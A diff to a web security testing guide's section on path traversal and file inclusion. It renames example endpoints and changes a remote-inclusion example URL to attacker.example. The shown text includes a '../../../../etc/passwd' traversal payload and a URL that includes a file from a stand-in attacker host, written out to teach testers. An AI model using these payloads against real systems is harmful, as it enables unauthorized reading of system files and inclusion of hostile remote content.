@@ -43,7 +43,7 @@ Here are some examples of the checks to be performed at this stage:
 - Are there request parameters which could be used for file-related operations?
 - Are there unusual file extensions?
 - Are there interesting variable names?
-    - `https://example.com/getUserProfile.jsp?item=ikki.html`
+    - `https://example.com/user/profile?item=ikki.html`
     - `https://example.com/index.php?file=content`
     - `https://example.com/main.cgi?home=index.htm`
 - Is it possible to identify cookies used by the web application for the dynamic generation of pages or templates?
@@ -52,18 +52,18 @@ Here are some examples of the checks to be performed at this stage:
 
 #### Testing Techniques
 
-The next stage of testing is analyzing the input validation functions present in the web application. Using the previous example, the dynamic page called `getUserProfile.jsp` loads static information from a file and shows the content to users. An attacker could insert the malicious string `../../../../etc/passwd` to include the password hash file of a Linux/UNIX system. Obviously, this kind of attack is possible only if the validation checkpoint fails; according to the file system privileges, the web application itself must be able to read the file.
+The next stage of testing is analyzing the input validation functions present in the web application. Using the previous example, the dynamic page `/user/profile` loads static information from a file and shows the content to users. An attacker could insert the malicious string `../../../../etc/passwd` to include the password hash file of a Linux/UNIX system. Obviously, this kind of attack is possible only if the validation checkpoint fails; according to the file system privileges, the web application itself must be able to read the file.
 
 > Note: To successfully test for this flaw, the tester needs to have knowledge of the system being tested and the location of the files being requested. There is no point requesting `/etc/passwd` from an IIS web server.
 
 ```text
-https://example.com/getUserProfile.jsp?item=../../../../etc/passwd
+https://example.com/user/profile?item=../../../../etc/passwd
 ```
 
 Another common example is including content from an external source:
 
 ```text
-https://example.com/index.php?file=https://www.owasp.org/malicioustxt
+https://example.com/index.php?file=https://attacker.example/malicious.txt
 ```
 
 The same can be applied to cookies or any other input vector that is used for dynamic page generation.
